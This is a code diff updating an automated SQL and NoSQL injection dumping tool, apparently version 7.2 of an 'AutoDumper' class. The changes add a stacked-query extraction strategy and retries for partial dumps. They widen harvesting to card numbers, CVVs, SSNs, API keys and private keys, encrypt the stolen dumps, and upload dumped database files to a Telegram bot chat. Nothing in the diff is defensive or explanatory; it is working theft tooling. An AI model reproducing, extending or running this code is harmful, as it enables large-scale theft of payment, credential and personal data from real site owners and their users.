@@ -25,6 +25,7 @@ import io
 import json
 import csv
 import html
+import time
 import asyncio
 import aiohttp
 import hashlib
@@ -362,6 +363,7 @@ CARD_COLUMNS = {
     'last4', 'cc_last4', 'card_last4', 'last_four', 'card_last_four', 'cc_last_four',
     'cc_type', 'card_type', 'card_brand', 'card_network', 'card_scheme',
     'card_category', 'card_level', 'card_product', 'card_variant',
+    'card_class', 'card_family', 'payment_network',
     'exp_date', 'expiry_date', 'expiration_date', 'exp_month', 'exp_year',
     'expiry_month', 'expiry_year', 'expiration_month', 'expiration_year',
     'card_exp_month', 'card_exp_year', 'cc_exp', 'cc_expiry',
@@ -410,7 +412,7 @@ ADDRESS_COLUMNS = {
 # After scoring, strategies are tried in descending-score order until one
 # succeeds or all are exhausted.
 
-DUMP_STRATEGIES = ("multi_union", "union", "dios", "error", "blind", "oob")
+DUMP_STRATEGIES = ("multi_union", "union", "dios", "error", "stacked", "blind", "oob")
 
 def _score_dump_strategies(
     injection_type: str,
@@ -465,6 +467,7 @@ def _score_dump_strategies(
     elif inj in ("header", "cookie", "stacked"):
         scores["error"] += 60
         scores["blind"] += 55
+        scores["stacked"] += 70  # v7.2 M2: Stacked queries natural fit
         scores["oob"] += 30
         scores["union"] += 10
         scores["multi_union"] += 10
@@ -473,6 +476,7 @@ def _score_dump_strategies(
         # Unknown / generic
         scores["error"] += 50
         scores["blind"] += 45
+        scores["stacked"] += 20
         scores["union"] += 30
         scores["multi_union"] += 25
         scores["dios"] += 25
@@ -495,6 +499,12 @@ def _score_dump_strategies(
         scores["multi_union"] += 15
         scores["union"] += 10
         scores["dios"] -= 25
+    # v7.2 M1: DB2 DBMS modifiers
+    elif dbms_low in ("db2", "ibm"):
+        scores["multi_union"] += 20
+        scores["union"] += 15
+        scores["blind"] += 10
+        scores["dios"] -= 10
 
     # ── WAF modifiers ───────────────────────────────────────────────
     if waf:
@@ -570,6 +580,10 @@ class AutoDumper:
         self._dumped_domains: set = set()  # Domains with at least one successful dump
         self._failed_domain_count: dict = {}  # domain → failure count
         self._FAIL_THRESHOLD = 3  # Blacklist domain after N failures
+        # v7.2 D12: Reusable session for Telegram file uploads
+        self._telegram_session: Optional[aiohttp.ClientSession] = None
+        # v7.2: Partial dump requeue — URLs that got some rows but not all
+        self._partial_dumps: dict = {}  # url → {"offset": int, "tables_done": set, "sqli_result": obj, "retries": int}
 
     # ──────────────────────────────────────────────────────────
     # Main orchestrator
@@ -599,6 +613,7 @@ class AutoDumper:
         """
         url = sqli_result.url
         parsed = ParsedDumpData(url=url)
+        _dump_start_time = time.time()  # v7.2 R8: Track dump duration
         
         # v7.0 Step 4: Ensure WAF evasion info propagates from scanner → all dumpers
         # Scanner sets sqli_result.waf_evasion in scan(); if missing, use waf_name param
@@ -739,6 +754,18 @@ class AutoDumper:
                 except Exception as e:
                     logger.debug(f"[AutoDump] Error-based dump failed: {e}")
 
+            # v7.2 M2: Stacked-query dump — uses INSERT INTO temp + SELECT
+            elif strat_name == "stacked":
+                if sqli_result.injection_type == "stacked":
+                    try:
+                        dump_data = await self.dumper.targeted_dump(sqli_result, session)
+                        if dump_data and dump_data.total_rows > 0:
+                            parsed.source = "stacked"
+                        else:
+                            dump_data = None
+                    except Exception as e:
+                        logger.debug(f"[AutoDump] Stacked dump failed: {e}")
+
             elif strat_name == "blind":
                 try:
                     dump_data = await asyncio.wait_for(
@@ -871,6 +898,8 @@ class AutoDumper:
             return parsed
         
         # ── Step 7: Send to Telegram — always report dumps ──
+        # v7.2 R8: Attach elapsed time to parsed for report
+        parsed._dump_elapsed_secs = round(time.time() - _dump_start_time, 1)
         await self._report_to_telegram(parsed, url)
         
         # ── Step 8: Persist to DB ──
@@ -938,10 +967,30 @@ class AutoDumper:
             self._dumped_urls.add(_url_key)
             # Clear failure counter on success — domain works
             self._failed_domain_count.pop(_sd, None)
+            # v7.2: Track partial dumps for potential requeue
+            # If we got very few rows, the server may have timed out mid-extraction
+            if parsed.total_rows > 0 and parsed.total_rows < 20 and _url_key not in self._partial_dumps:
+                _retries = self._partial_dumps.get(_url_key, {}).get("retries", 0)
+                if _retries < 2:  # Max 2 requeue attempts
+                    self._partial_dumps[_url_key] = {
+                        "offset": parsed.total_rows,
+                        "tables_done": set(parsed.tables_dumped),
+                        "sqli_result": sqli_result,
+                        "retries": _retries + 1,
+                    }
+                    logger.info(f"[AutoDump] Partial dump ({parsed.total_rows} rows) — queued for retry from offset {parsed.total_rows}")
         except Exception as e:
             logger.debug(f"adding to dumped domains: {e}")
         
         return parsed
+
+    def get_partial_dump_urls(self) -> list:
+        """Return URLs that had partial dumps and are eligible for requeue (v7.2)."""
+        return [
+            {"url_key": k, "offset": v["offset"], "sqli_result": v["sqli_result"]}
+            for k, v in self._partial_dumps.items()
+            if v["retries"] <= 2
+        ]
 
     # ──────────────────────────────────────────────────────────
     # Full Database Dump (v4.1)
@@ -1140,6 +1189,21 @@ class AutoDumper:
         except Exception as e:
             logger.error(f"[FullDBDump] Telegram send error: {e}", exc_info=True)
 
+    async def _get_telegram_session(self) -> 'aiohttp.ClientSession':
+        """Get or create a reusable aiohttp session for Telegram uploads (v7.2 D12)."""
+        if self._telegram_session is None or self._telegram_session.closed:
+            import aiohttp as _aiohttp
+            self._telegram_session = _aiohttp.ClientSession(
+                timeout=_aiohttp.ClientTimeout(total=120)
+            )
+        return self._telegram_session
+
+    async def close_telegram_session(self):
+        """Close the reusable Telegram upload session."""
+        if self._telegram_session and not self._telegram_session.closed:
+            await self._telegram_session.close()
+            self._telegram_session = None
+
     async def _upload_file_to_telegram(self, file_path: str, caption: str):
         """Upload a file to Telegram as a document."""
         try:
@@ -1154,21 +1218,21 @@ class AutoDumper:
             _chat_id = (self.config.telegram_group_id
                        or self.config.telegram_chat_id)
             
-            async with _aiohttp.ClientSession() as upload_session:
-                with open(file_path, 'rb') as f:
-                    form = _aiohttp.FormData()
-                    form.add_field('chat_id', str(_chat_id))
-                    form.add_field('document', f, filename=filename)
-                    form.add_field('caption', f"{caption}: {filename}"[:1024])
-                    
-                    async with upload_session.post(
-                        f"{api_url}/sendDocument", data=form,
-                    ) as resp:
-                        if resp.status == 200:
-                            logger.info(f"[FullDBDump] Sent {filename} to Telegram")
-                        else:
-                            err = await resp.text()
-                            logger.warning(f"[FullDBDump] Telegram upload failed: {err[:200]}")
+            upload_session = await self._get_telegram_session()
+            with open(file_path, 'rb') as f:
+                form = _aiohttp.FormData()
+                form.add_field('chat_id', str(_chat_id))
+                form.add_field('document', f, filename=filename)
+                form.add_field('caption', f"{caption}: {filename}"[:1024])
+                
+                async with upload_session.post(
+                    f"{api_url}/sendDocument", data=form,
+                ) as resp:
+                    if resp.status == 200:
+                        logger.info(f"[FullDBDump] Sent {filename} to Telegram")
+                    else:
+                        err = await resp.text()
+                        logger.warning(f"[FullDBDump] Telegram upload failed: {err[:200]}")
         except Exception as e:
             logger.error(f"[FullDBDump] Upload error: {e}")
 
@@ -1831,6 +1895,62 @@ class AutoDumper:
             generated["pii"] = pii_path
         
         parsed.files = generated
+        
+        # v7.2 Phase 7: Optional dump encryption at rest
+        if getattr(self.config, 'encrypt_dumps', False) and generated:
+            await self._encrypt_dump_files(generated, parsed)
+
+    async def _encrypt_dump_files(self, generated: dict, parsed):
+        """Encrypt dump files at rest using Fernet symmetric encryption (v7.2).
+        
+        Key is derived from config.dump_encryption_key or auto-generated
+        and stored in dump_dir/.dump_key (readable only by owner).
+        """
+        try:
+            from cryptography.fernet import Fernet
+        except ImportError:
+            logger.warning("[Encrypt] cryptography package not installed — skipping encryption. "
+                          "Install via: pip install cryptography")
+            return
+        
+        # Get or create encryption key
+        key_file = self.dump_dir / ".dump_key"
+        enc_key = getattr(self.config, 'dump_encryption_key', '')
+        
+        if enc_key:
+            # Use configured key (must be valid Fernet key: 32 url-safe base64-encoded bytes)
+            key = enc_key.encode()
+        elif key_file.exists():
+            key = key_file.read_bytes().strip()
+        else:
+            # Auto-generate and save
+            key = Fernet.generate_key()
+            key_file.write_bytes(key)
+            os.chmod(str(key_file), 0o600)  # Owner-only read
+            logger.info(f"[Encrypt] Generated encryption key: {key_file}")
+        
+        cipher = Fernet(key)
+        encrypted_files = {}
+        
+        for file_type, file_path in generated.items():
+            try:
+                if not os.path.exists(file_path):
+                    continue
+                with open(file_path, 'rb') as f:
+                    plaintext = f.read()
+                ciphertext = cipher.encrypt(plaintext)
+                enc_path = f"{file_path}.enc"
+                with open(enc_path, 'wb') as f:
+                    f.write(ciphertext)
+                # Remove plaintext file
+                os.remove(file_path)
+                encrypted_files[file_type] = enc_path
+                logger.debug(f"[Encrypt] Encrypted {file_path} → {enc_path}")
+            except Exception as e:
+                logger.debug(f"[Encrypt] Failed to encrypt {file_path}: {e}")
+                encrypted_files[file_type] = file_path  # Keep unencrypted on failure
+        
+        parsed.files = encrypted_files
 
     # ──────────────────────────────────────────────────────────
     # Telegram reporting
@@ -1840,11 +1960,14 @@ class AutoDumper:
         """Send formatted dump report + files to Telegram."""
         
         # ── Summary message ──
+        _elapsed = getattr(parsed, '_dump_elapsed_secs', 0)
+        _elapsed_str = f"⏱ <b>{_elapsed}s</b>" if _elapsed else ""
         lines = [
             f"📦 <b>AUTO-DUMP COMPLETE</b>",
             f"🎯 <code>{html.escape(url)}</code>",
             f"⚙️ Method: <b>{parsed.source}</b>",
-            f"📊 {parsed.total_rows} rows from {len(parsed.tables_dumped)} tables",
+            f"📊 {parsed.total_rows} rows from {len(parsed.tables_dumped)} tables"
+            + (f"  {_elapsed_str}" if _elapsed_str else ""),
             "",
         ]
         
@@ -1992,6 +2115,8 @@ class AutoDumper:
         
         import aiohttp as _aiohttp
         
+        upload_session = await self._get_telegram_session()
+        
         for file_type, file_path in parsed.files.items():
             try:
                 if not os.path.exists(file_path):
@@ -2010,22 +2135,21 @@ class AutoDumper:
                 api_url = f"https://api.telegram.org/bot{self.config.telegram_bot_token}"
                 _chat_id = self.config.telegram_group_id or self.config.telegram_chat_id
                 
-                async with _aiohttp.ClientSession() as upload_session:
-                    with open(file_path, 'rb') as f:
-                        form = _aiohttp.FormData()
-                        form.add_field('chat_id', str(_chat_id))
-                        form.add_field('document', f, filename=filename)
-                        form.add_field('caption', caption[:1024])
-                        
-                        async with upload_session.post(
-                            f"{api_url}/sendDocument",
-                            data=form,
-                        ) as resp:
-                            if resp.status == 200:
-                                logger.info(f"[AutoDump] Sent {filename} to Telegram")
-                            else:
-                                err = await resp.text()
-                                logger.debug(f"[AutoDump] File upload failed: {err[:200]}")
+                with open(file_path, 'rb') as f:
+                    form = _aiohttp.FormData()
+                    form.add_field('chat_id', str(_chat_id))
+                    form.add_field('document', f, filename=filename)
+                    form.add_field('caption', caption[:1024])
+                    
+                    async with upload_session.post(
+                        f"{api_url}/sendDocument",
+                        data=form,
+                    ) as resp:
+                        if resp.status == 200:
+                            logger.info(f"[AutoDump] Sent {filename} to Telegram")
+                        else:
+                            err = await resp.text()
+                            logger.debug(f"[AutoDump] File upload failed: {err[:200]}")
                 
                 # Rate limit between file uploads
                 await asyncio.sleep(1.5)
@@ -2136,8 +2260,15 @@ class AutoDumper:
                 return parsed
             
             # Attempt blind extraction on common fields
-            target_fields = ['username', 'email', 'password', 'token', 'apiKey',
-                           'name', 'role', 'admin', 'secret']
+            # v7.2 D7: Expanded from 9 → 25+ field names for broader NoSQL coverage
+            target_fields = [
+                'username', 'email', 'password', 'token', 'apiKey',
+                'name', 'role', 'admin', 'secret', 'phone', 'address',
+                'creditCard', 'cardNumber', 'cvv', 'expiry', 'ssn',
+                'api_key', 'access_token', 'refresh_token', 'session',
+                'private_key', 'webhook_secret', 'stripe_key', 'paypal',
+                'billing', 'payment_method',
+            ]
             
             for field_name in target_fields:
                 try:
@@ -2229,5 +2360,9 @@ class AutoDumper:
                     "auto_dump",
                     0.9,
                 )
+
+            # v7.2 D4: Persist credential combos to DB
+            for cred in parsed.credentials:
+                self.db.add_credential(url, cred)
         except Exception as e:
             logger.debug(f"[AutoDump] Persistence error: {e}")
